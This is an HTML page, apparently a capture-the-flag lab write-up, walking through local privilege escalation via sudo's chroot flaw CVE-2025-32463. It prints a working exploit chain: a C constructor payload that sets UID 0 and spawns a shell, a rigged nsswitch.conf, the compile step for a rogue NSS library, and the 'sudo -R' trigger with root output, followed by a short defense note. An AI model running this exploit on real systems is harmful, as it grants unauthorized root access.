@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Privilege Escalation: a sudo/SUID Chroot Flaw</title>
+<style>
+  body { font: 15px/1.5 "Segoe UI", system-ui, sans-serif; max-width: 780px; margin: 0 auto; padding: 28px 20px; color: #1b2733; background: #fff; }
+  h1 { margin: 0 0 4px; font-size: 24px; }
+  h1::after { content: ""; display: block; width: 84px; height: 4px; margin-top: 8px; border-radius: 2px; background: linear-gradient(90deg, #40cdc4, #7d7de1); }
+  h2 { font-size: 18px; margin: 26px 0 6px; }
+  h3 { font-size: 15px; margin: 16px 0 4px; }
+  p { margin: 6px 0; }
+  code { font-family: Consolas, monospace; background: #eef2f6; padding: 1px 4px; border-radius: 3px; font-size: .92em; }
+  pre { background: #08121c; color: #e6edf3; padding: 10px 14px; border-radius: 6px; overflow-x: auto; font-size: 13px; margin: 8px 0; }
+  pre code { background: none; padding: 0; color: inherit; }
+  .term .ps { color: #8ae234; user-select: none; }
+  .term .c { color: #8ae234; font-weight: bold; }
+  .term .o { color: #34e2e2; }
+  .term .str { color: #fce94f; }
+  .term .v { color: #ad7fa8; }
+  .term .p { color: #729fcf; }
+  .term .cm { color: #7f8a96; font-style: italic; }
+  table { border-collapse: collapse; width: 100%; font-size: 14px; margin: 8px 0; }
+  th, td { border: 1px solid #d5dde5; padding: 6px 10px; text-align: left; vertical-align: top; }
+  th { background: #eef2f6; }
+  .warn { background: #fff4e5; border-left: 4px solid #e8a33d; padding: 8px 12px; margin: 10px 0; }
+  .badge { display: inline-block; font-size: 12px; font-weight: bold; color: #7d7de1; border: 1px solid #7d7de1; border-radius: 4px; padding: 1px 6px; margin-right: 6px; }
+  @media print { body { font-size: 11px; padding: 0; } pre { font-size: 10px; white-space: pre-wrap; } @page { size: A4; margin: 12mm; } }
+</style>
+</head>
+<body>
+
+<h1>Privilege Escalation: a sudo Chroot Flaw (CVE-2025-32463)</h1>
+<p>A walkthrough of turning a low-privilege shell into root, by tricking <code>sudo</code> into loading a file you control before it checks whether you are even allowed to run <code>sudo</code>.</p>
+
+<h2>Core idea</h2>
+<p><strong>Privilege escalation</strong> means moving from a low-privilege account to one with more power, by exploiting a bug or a misconfiguration.</p>
+<ul>
+<li><strong>Vertical escalation:</strong> going up, from an ordinary user to root (UID 0). That is what this walkthrough does.</li>
+<li><strong>Horizontal escalation:</strong> moving sideways, to a different account at the same privilege level.</li>
+</ul>
+<p>Programs that run with extra privilege are a natural target. A binary with the <strong>SUID bit</strong> set (shown as <code>-rwsr-xr-x</code> in <code>ls -l</code>) runs as its <em>owner</em>, not as the user who launched it — so a SUID root binary runs as root even when you start it. <code>sudo</code> is the same idea: it is designed to run chosen commands as root for an approved user. If either kind of program can be tricked into loading attacker-controlled code <em>before</em> it checks who is allowed to do what, that code runs with root's privileges.</p>
+
+<div class="warn"><strong>The flaw (CVE-2025-32463):</strong> sudo 1.9.15p5 resolves the path given to its <code>--chroot</code> / <code>-R</code> option <em>before</em> it checks the <code>/etc/sudoers</code> policy file. Pointing <code>-R</code> at a directory you control makes sudo treat that directory as the system root while it looks things up — including the library and name-lookup configuration it loads — even if you have no sudo rights at all.</div>
+
+<h2>The case</h2>
+<p>User <code>bandit-hunter</code> has no entry in <code>/etc/sudoers</code> and owns no SUID binaries of their own, but the machine <code>techo-relay</code> runs the vulnerable sudo version. The goal: get a root shell and read <code>/root/flag.txt</code>.</p>
+<pre class="term"><code><span class="ps">└──╼ <b>$</b> </span><span class="c">sudo</span> <span class="o">-V</span> | <span class="c">head</span> <span class="o">-n</span><span class="str">1</span>
+Sudo version 1.9.15p5
+<span class="ps">└──╼ <b>$</b> </span><span class="c">whoami</span>
+bandit-hunter
+<span class="ps">└──╼ <b>$</b> </span><span class="c">sudo</span> <span class="o">-l</span>
+Sorry, user bandit-hunter may not run sudo on techo-relay.</code></pre>
+<p>That last line confirms there is no legitimate path to root with sudo — the version number is the actual way in.</p>
+
+<h2>Walkthrough</h2>
+<p>Four stages: <strong>Enumerate → Understand → Exploit → Verify.</strong> Everything happens in <code>/home/bandit-hunter</code>.</p>
+
+<h3>1. Write the payload: <code>library.c</code></h3>
+<p>A C <strong>constructor</strong> is a function that runs automatically the moment its shared library is loaded into memory — before any normal code gets a chance to run. Here it claims root's identity and spawns a shell.</p>
+<pre><code>#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+
+void _init() __attribute__((constructor));
+
+void _init() {
+    setreuid(0, 0);   // become root (UID 0)
+    setregid(0, 0);   // become root's group (GID 0)
+    system("/bin/bash -p");
+}</code></pre>
+
+<h3>2. Build a fake root: <code>exploit.sh</code></h3>
+<p>sudo's <code>-R</code> flag will treat a folder of your choice as if it were <code>/</code>. The script builds that folder (<code>woot</code>) and copies in just enough of a real system for the lookup sudo performs to succeed.</p>
+<pre class="term"><code><span class="ps">└──╼ <b>$</b> </span><span class="c">mkdir</span> <span class="p">woot</span>
+<span class="ps">└──╼ <b>$</b> </span><span class="c">cp</span> <span class="p">/etc/group</span> <span class="p">woot/</span>                <span class="cm"># so group lookups inside the fake root don't fail</span></code></pre>
+
+<h3>3. Hijack library lookups: <code>nsswitch.conf</code></h3>
+<p><code>/etc/nsswitch.conf</code> tells the system which library to consult for lookups such as users, groups and passwords. Inside the fake root, a rewritten copy points that lookup at a library you supply:</p>
+<pre><code>passwd: files woot
+group:  files woot</code></pre>
+<p>Placed at <code>woot/etc/nsswitch.conf</code>, this says: for a passwd/group lookup, also consult a module named <code>libnss_woot.so.2</code> — the exact file the next step creates.</p>
+
+<h3>4. Compile the rogue library</h3>
+<pre class="term"><code><span class="ps">└──╼ <b>$</b> </span><span class="c">mkdir</span> <span class="o">-p</span> <span class="p">woot/lib/x86_64-linux-gnu/</span>
+<span class="ps">└──╼ <b>$</b> </span><span class="c">gcc</span> <span class="o">-shared</span> <span class="o">-fPIC</span> <span class="o">-o</span> <span class="p">woot/lib/x86_64-linux-gnu/libnss_woot.so.2</span> <span class="p">library.c</span></code></pre>
+<p>The filename must match exactly what <code>nsswitch.conf</code> asked for (<code>woot</code> → <code>libnss_<strong>woot</strong>.so.2</code>), so the dynamic loader finds and loads it.</p>
+
+<h3>5. Trigger the flaw</h3>
+<pre class="term"><code><span class="ps">└──╼ <b>$</b> </span><span class="c">sudo</span> <span class="o">-R</span> <span class="p">woot</span> <span class="p">woot</span></code></pre>
+<p>sudo resolves the chroot path (<code>woot</code>) and reads <code>woot/etc/nsswitch.conf</code> <em>before</em> it checks whether <code>bandit-hunter</code> is in <code>/etc/sudoers</code>. Following that config, it loads <code>libnss_woot.so.2</code> — while still running as root — and the constructor inside fires immediately.</p>
+
+<h3>6. Catch and verify the root shell</h3>
+<pre class="term"><code>bandit-hunter@techo-relay:~$ <span class="c">sudo</span> <span class="o">-R</span> <span class="p">woot</span> <span class="p">woot</span>
+root@techo-relay:/# <span class="c">id</span>
+uid=0(root) gid=0(root) groups=0(root)
+root@techo-relay:/# <span class="c">cat</span> <span class="p">/root/flag.txt</span>
+THM{...}</code></pre>
+<p><code>id</code> reporting <code>uid=0(root)</code> confirms the escalation. The prompt itself already gave it away, changing from <code>bandit-hunter@techo-relay:~$</code> to <code>root@techo-relay:/#</code>.</p>
+
+<h2>Quick reference</h2>
+<table>
+<tr><th>Component / command</th><th>Role in the attack</th></tr>
+<tr><td><code>-rwsr-xr-x</code> (SUID)</td><td>Lets a binary run with its <em>owner's</em> privileges, not the caller's.</td></tr>
+<tr><td><code>library.c</code></td><td>Holds the constructor payload: <code>setreuid(0,0)</code> + a root shell.</td></tr>
+<tr><td><code>nsswitch.conf</code></td><td>Redirects a system lookup to your malicious shared library.</td></tr>
+<tr><td><code>sudo -R woot woot</code></td><td>Resolves the fake root <em>before</em> sudo checks <code>/etc/sudoers</code> — the actual bug.</td></tr>
+<tr><td><code>id</code></td><td>Confirms the effective user is now <code>uid=0(root)</code>.</td></tr>
+</table>
+
+<h2>Notes</h2>
+<p><strong>Reading the permission bits:</strong> <code>-rwSr-xr-x</code> (capital <code>S</code>) still has the SUID bit set, but the owner's execute bit is missing — so the file cannot actually be run. Lower-case <code>s</code> means both SUID and execute are set; a capital letter anywhere in that position means the special bit is set without its matching execute bit.</p>
+<p><strong>Defense:</strong> upgrade sudo to <strong>1.9.17p1 or later</strong>, which fixes CVE-2025-32463 by enforcing the sudoers check before path resolution. More generally: treat any option that lets a privileged tool resolve a path, load a config, or load a library under your control as a potential bypass of its own access checks — test what gets read, in what order, relative to when permissions are actually verified.</p>
+
+</body>
+</html>
